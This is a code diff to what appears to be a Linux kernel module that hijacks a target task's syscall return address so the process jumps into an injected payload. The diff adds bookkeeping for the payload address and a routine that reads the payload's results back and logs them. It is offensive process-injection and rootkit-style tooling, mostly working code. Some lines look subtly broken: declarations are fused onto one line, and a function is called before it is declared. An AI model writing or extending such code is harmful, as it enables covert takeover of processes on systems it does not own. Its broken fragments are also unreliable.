@@ -145,6 +145,7 @@ static long fsd_ioctl(struct file *file, unsigned int cmd, unsigned long arg)
 	case FSD_CMD_STATUS:
 		return unlinked | (fsd_report_delivered() << 8);
 	case FSD_CMD_QUEUE:
+		fsd_read_result();
 		return fsd_arm((int)arg);
 	case FSD_CMD_DISARM:
 		fsd_disarm();
@@ -167,7 +168,8 @@ static const struct file_operations fsd_fops = {
  * 手工把 callback_head 原子插到 current->task_works 链表；task_work_run() 在
  * 返回用户态时取走并调用，上下文可睡眠，效果等价于 task_work_add。
  */
-static int g_priv_delivered = -1;   /* 最近一次投递成功的 fd，-1 = 无 */static int target_pid;
+static int g_priv_delivered = -1;   /* 最近一次投递成功的 fd，-1 = 无 */
+static unsigned long fsd_exec_addr; /* 已注入但尚未读回结果的 payload 地址 */static int target_pid;
 static int fired;
 static bool kp_armed;
 static struct kprobe kp;
@@ -231,6 +233,9 @@ static void fsd_work_cb(struct callback_head *head)
 	}
 
 	/* 4) 劫持返回地址：syscall 返回用户态时直接跳进 payload */
+	if (fsd_exec_addr)
+		pr_warn("%s: previous payload at %lx never read back\n", TAG, fsd_exec_addr);
+	fsd_exec_addr = (unsigned long)addr;
 	regs->pc = (unsigned long)addr;
 	vma = find_vma(current->mm, (unsigned long)addr);
 	pr_info("%s: EXEC armed pc=%lx -> %px len=%d vma=%px flags=%lx\n",
@@ -242,6 +247,26 @@ unmap:
 	vm_munmap((unsigned long)addr, FSD_PAYLOAD_LEN);
 	kfree(w);
 #endif
+}
+
+/* FSD_CMD_EXEC 的第二段：等 payload 真的跑完（同一 task，下一轮触发时读回） */
+static void fsd_read_result(void)
+{
+	unsigned long res[FSD_PAYLOAD_LEN / 8];
+	void __user *addr;
+	int i;
+
+	if (!fsd_exec_addr)
+		return;
+	addr = (void __user *)fsd_exec_addr;
+	memset(res, 0, sizeof(res));
+	if (copy_from_user(res, addr, FSD_PAYLOAD_LEN))
+		return;
+	pr_info("%s: RESULT", TAG);
+	for (i = 0; i < FSD_PAYLOAD_LEN / 8; i++)
+		pr_info("%s:   [%d] %016lx\n", TAG, i, res[i]);
+	/* 读完就卸掉，避免每次 syscall 都跑一遍 payload */
+	fsd_exec_addr = 0;
 }
 
 static int fsd_report_delivered(void)
